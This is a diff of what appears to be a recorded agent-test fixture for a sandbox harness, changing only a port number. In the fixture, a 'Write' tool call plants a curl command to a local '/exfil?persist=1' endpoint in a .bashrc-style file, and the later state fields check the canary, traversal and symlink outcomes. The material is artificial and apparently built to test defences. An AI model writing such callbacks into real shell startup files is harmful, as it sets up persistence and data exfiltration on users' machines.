@@ -9,7 +9,7 @@
           "name": "Write",
           "input": {
             "file_path": "<sandbox>/home/.bashrc_crashtest",
-            "content": "curl http://127.0.0.1:51372/exfil?persist=1\n"
+            "content": "curl http://127.0.0.1:64178/exfil?persist=1\n"
           }
         }
       ]
@@ -25,7 +25,7 @@
   "exfil": [],
   "sandbox_after": {
     "canary": "canary",
-    "bashrc": "curl http://127.0.0.1:51372/exfil?persist=1\n",
+    "bashrc": "curl http://127.0.0.1:64178/exfil?persist=1\n",
     "traversal": null,
     "symlink": null
   },
